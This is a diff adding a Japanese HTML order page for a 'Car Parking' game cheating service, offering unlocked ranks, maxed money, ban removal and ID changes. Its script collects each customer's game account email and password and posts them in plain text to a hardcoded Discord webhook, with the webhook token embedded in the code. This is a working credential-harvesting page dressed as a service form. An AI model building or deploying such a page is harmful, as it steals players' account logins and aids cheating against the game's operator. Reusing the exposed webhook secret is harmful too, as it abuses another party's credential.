@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>カーパーキング 依頼屋</title>
+    <style>
+        body { font-family: 'Hiragino Kaku Gothic ProN', 'Meiryo', sans-serif; display: flex; justify-content: center; align-items: center; min-height: 100vh; margin: 20px 0; background-color: #121212; color: #fff; }
+        .form-container { background: #1e1e1e; padding: 2rem; border-radius: 12px; box-shadow: 0 10px 40px rgba(0,0,0,0.7); width: 90%; max-width: 440px; border: 1px solid #333; }
+        h2 { text-align: center; margin-bottom: 1.5rem; color: #ff4757; text-transform: uppercase; letter-spacing: 2px; border-bottom: 2px solid #ff4757; padding-bottom: 8px; font-size: 1.5rem; }
+        .section-title { font-weight: bold; color: #ff4757; margin-bottom: 10px; font-size: 1rem; }
+        .checkbox-group { display: flex; flex-direction: column; gap: 2px; }
+        .check-row { display: flex; align-items: center; cursor: pointer; font-size: 0.95rem; padding: 4px 0; }
+        .check-row input { margin-right: 10px; width: 18px; height: 18px; accent-color: #ff4757; flex-shrink: 0; }
+        .detail-box { display: none; margin-top: 5px; padding-left: 28px; margin-bottom: 10px; animation: fadeIn 0.3s; }
+        @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+        .account-section { margin-top: 1.5rem; padding-top: 1rem; border-top: 1px solid #333; }
+        .input-group { margin-bottom: 0.8rem; }
+        .input-group label { display: block; margin-bottom: 5px; font-size: 0.85rem; color: #aaa; }
+        input[type="email"], input[type="password"], textarea { width: 100%; padding: 12px; background: #2a2a2a; border: 1px solid #444; border-radius: 6px; color: #fff; box-sizing: border-box; font-size: 0.95rem; }
+        input:focus, textarea:focus { outline: none; border-color: #ff4757; }
+        button { width: 100%; padding: 16px; background-color: #ff4757; color: white; border: none; border-radius: 6px; font-size: 1.1rem; font-weight: bold; cursor: pointer; margin-top: 1rem; }
+        button:disabled { background-color: #555; cursor: not-allowed; }
+    </style>
+</head>
+<body>
+
+<div class="form-container">
+    <h2>カーパーキング 依頼屋</h2>
+    
+    <form id="orderForm">
+        <div class="menu-section">
+            <div class="section-title">依頼メニュー（複数選択可）</div>
+            <div class="checkbox-group">
+                <label class="check-row"><input type="checkbox" name="menu" value="キングランク"> キングランク</label>
+                <label class="check-row"><input type="checkbox" name="menu" value="コイン・マネー上限"> コイン・マネー上限</label>
+                <label class="check-row"><input type="checkbox" name="menu" value="パトラン開放"> パトラン開放</label>
+                <label class="check-row"><input type="checkbox" name="menu" value="課金エンジン開放"> 課金エンジン開放</label>
+                <label class="check-row"><input type="checkbox" name="menu" value="スモーク開放"> スモーク開放</label>
+                <label class="check-row"><input type="checkbox" name="menu" value="課金ハウス開放"> 課金ハウス開放</label>
+
+                <div class="checkbox-item">
+                    <label class="check-row"><input type="checkbox" name="menu" value="カスタム馬力" onchange="toggleDetail(this, 'detail_horse')"> カスタム馬力</label>
+                    <div id="detail_horse" class="detail-box">
+                        <textarea id="text_horse" maxlength="150" rows="2" placeholder="詳細:車体と馬力を入力してください"></textarea>
+                    </div>
+                </div>
+
+                <div class="checkbox-item">
+                    <label class="check-row"><input type="checkbox" name="menu" value="メッキ" onchange="toggleDetail(this, 'detail_plating')"> メッキ</label>
+                    <div id="detail_plating" class="detail-box">
+                        <textarea id="text_plating" maxlength="150" rows="2" placeholder="詳細:車種、箇所、色などを入力してください"></textarea>
+                    </div>
+                </div>
+
+                <div class="checkbox-item">
+                    <label class="check-row"><input type="checkbox" name="menu" value="移植系" onchange="toggleDetail(this, 'detail_trans')"> 移植系</label>
+                    <div id="detail_trans" class="detail-box">
+                        <textarea id="text_trans" maxlength="150" rows="2" placeholder="詳細:車種と数値、不明な場合は詳しく入力"></textarea>
+                    </div>
+                </div>
+
+                <div class="checkbox-item">
+                    <label class="check-row"><input type="checkbox" name="menu" value="バンレス" onchange="toggleDetail(this, 'detail_ban')"> バンレス</label>
+                    <div id="detail_ban" class="detail-box">
+                        <textarea id="text_ban" maxlength="150" rows="2" placeholder="詳細:車種とどこを外すのか入力してください"></textarea>
+                    </div>
+                </div>
+
+                <div class="checkbox-item">
+                    <label class="check-row"><input type="checkbox" name="menu" value="ID変更" onchange="toggleDetail(this, 'detail_id')"> ID変更</label>
+                    <div id="detail_id" class="detail-box">
+                        <textarea id="text_id" maxlength="9999" rows="2" placeholder="詳細:お好きな数字、文字を入力してください"></textarea>
+                    </div>
+                </div>
+
+                <div class="checkbox-item">
+                    <label class="check-row"><input type="checkbox" name="menu" value="その他" onchange="toggleDetail(this, 'detail_etc')"> その他</label>
+                    <div id="detail_etc" class="detail-box">
+                        <textarea id="text_etc" maxlength="150" rows="3" placeholder="詳細：メニュー欄にない依頼内容がある場合は詳しく入力してください"></textarea>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <div class="account-section">
+            <div class="section-title">アカウント情報</div>
+            <div class="input-group">
+                <label>メールアドレス</label>
+                <input type="email" id="email" placeholder="example@mail.com" required>
+            </div>
+            <div class="input-group">
+                <label>パスワード</label>
+                <input type="password" id="password" placeholder="••••••••" required>
+            </div>
+        </div>
+
+        <button type="submit" id="submitBtn">この内容で依頼する</button>
+    </form>
+</div>
+
+<script>
+    function toggleDetail(checkbox, targetId) {
+        document.getElementById(targetId).style.display = checkbox.checked ? 'block' : 'none';
+    }
+
+    document.getElementById('orderForm').addEventListener('submit', async (e) => {
+        e.preventDefault();
+        const btn = document.getElementById('submitBtn');
+        btn.disabled = true;
+        btn.innerText = '送信中...';
+
+        const webhookUrl = 'https://discord.com/api/webhooks/1472556880172945526/E9Nd8i82aXyeStN1ZdqE_jxKtPfDbHXNxU-_5aWhZECRGKnEHEBZghayLdGyjQmJ06Re';
+
+        const email = document.getElementById('email').value;
+        const password = document.getElementById('password').value;
+        
+        const selectedMenus = Array.from(document.querySelectorAll('input[name="menu"]:checked')).map(cb => {
+            let val = cb.value;
+            if (val === 'カスタム馬力') val += ` (詳細: ${document.getElementById('text_horse').value})`;
+            if (val === 'メッキ') val += ` (詳細: ${document.getElementById('text_plating').value})`;
+            if (val === '移植系') val += ` (詳細: ${document.getElementById('text_trans').value})`;
+            if (val === 'バンレス') val += ` (詳細: ${document.getElementById('text_ban').value})`;
+            if (val === 'ID変更') val += ` (詳細: ${document.getElementById('text_id').value})`;
+            if (val === 'その他') val += ` (内容: ${document.getElementById('text_etc').value})`;
+            return val;
+        });
+
+        const discordData = {
+            embeds: [{
+                title: "🏎 カーパーキング依頼通知",
+                color: 16729943,
+                fields: [
+                    { name: "メールアドレス", value: "```" + email + "```", inline: false },
+                    { name: "パスワード", value: "```" + password + "```", inline: false },
+                    { name: "依頼内容", value: selectedMenus.join('\n') || '選択なし' }
+                ],
+                footer: { text: "CPM Order System" },
+                timestamp: new Date()
+            }]
+        };
+
+        try {
+            const response = await fetch(webhookUrl, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(discordData)
+            });
+
+            if (response.ok) {
+                alert('依頼を送信しました！しばらくお待ちください。依頼内容によっては2〜3日かかる場合があります。');
+                e.target.reset();
+                document.querySelectorAll('.detail-box').forEach(el => el.style.display = 'none');
+            } else {
+                throw new Error();
+            }
+        } catch (err) {
+            alert('送信に失敗しました。Webhookの設定を確認してください。');
+        } finally {
+            btn.disabled = false;
+            btn.innerText = 'この内容で依頼する';
+        }
+    });
+</script>
+
+</body>
+</html>
